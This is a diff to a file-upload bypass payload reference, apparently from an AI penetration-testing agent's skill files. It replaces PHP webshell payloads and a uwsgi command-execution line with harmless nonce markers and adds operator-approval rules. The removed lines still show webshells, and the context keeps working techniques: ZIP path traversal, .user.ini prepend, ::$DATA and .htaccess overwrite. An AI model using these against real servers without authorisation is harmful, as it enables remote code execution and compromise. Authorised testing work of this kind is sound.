@@ -9,6 +9,8 @@ source_license: MIT; see THIRD_PARTY_NOTICES.md
 # File Upload Bypass Payloads
 
 > Notation: `PAYLOAD: php <code>` stands for `<code>` wrapped in a PHP open/close tag; expand it when building the request.
+> The code is a benign nonce marker: execution is proven when the served file prints the nonce's
+> hash. A persistent or interactive webshell is never the proof (`agent/skills/file-upload-testing/SKILL.md`).
 
 > Source: PayloadsAllTheThings — Upload Insecure Files
 
@@ -94,7 +96,7 @@ PK\x03\x04              -> ZIP
 
 ```php
 GIF89a
-PAYLOAD: php system($_GET['cmd'])
+PAYLOAD: php echo md5('vigil-<nonce>');
 ```
 
 ## SVG XSS
@@ -119,7 +121,7 @@ Create a ZIP with traversal paths:
 import zipfile
 
 with zipfile.ZipFile('evil.zip', 'w') as z:
-    z.writestr('../../var/www/html/shell.php', 'PAYLOAD: php system($_GET["cmd"])')
+    z.writestr('../../var/www/html/vigil-<nonce>.php', "PAYLOAD: php echo md5('vigil-<nonce>');")
 ```
 
 ```bash
@@ -133,11 +135,14 @@ zip --symlinks evil.zip symlink.txt
 ### JPEG + PHP
 
 ```bash
-exiftool -Comment='PAYLOAD: php system($_GET["cmd"])' payload.jpg
+exiftool -Comment="PAYLOAD: php echo md5('vigil-<nonce>');" payload.jpg
 # Rename to payload.php.jpg or use double extension bypass
 ```
 
 ## .user.ini (PHP)
+
+Persistent target change: it alters how every PHP file in the directory runs, so it needs operator
+approval first (`agent/shared-constraints.md` §1).
 
 ```ini
 auto_prepend_file=shell.jpg
@@ -154,6 +159,10 @@ shell.php::$DATA
 Upload with `::$DATA` suffix — Windows strips the ADS notation, saving as `shell.php`.
 
 ## Configuration File Overwrite
+
+Each overwrite below is a persistent target change that can break the application: operator
+approval first (`agent/shared-constraints.md` §1), then a uniquely named upload directory where the
+target allows it, and the original restored afterwards.
 
 ### .htaccess (Apache)
 
@@ -191,5 +200,5 @@ Upload as `.htaccess`, then upload `shell.rce`.
 ```ini
 [uwsgi]
 ; execute command on config load
-exec = /bin/bash -c 'id > /tmp/pwned'
+exec = /bin/sh -c 'echo vigil-<nonce> > /tmp/vigil-<nonce>'
 ```
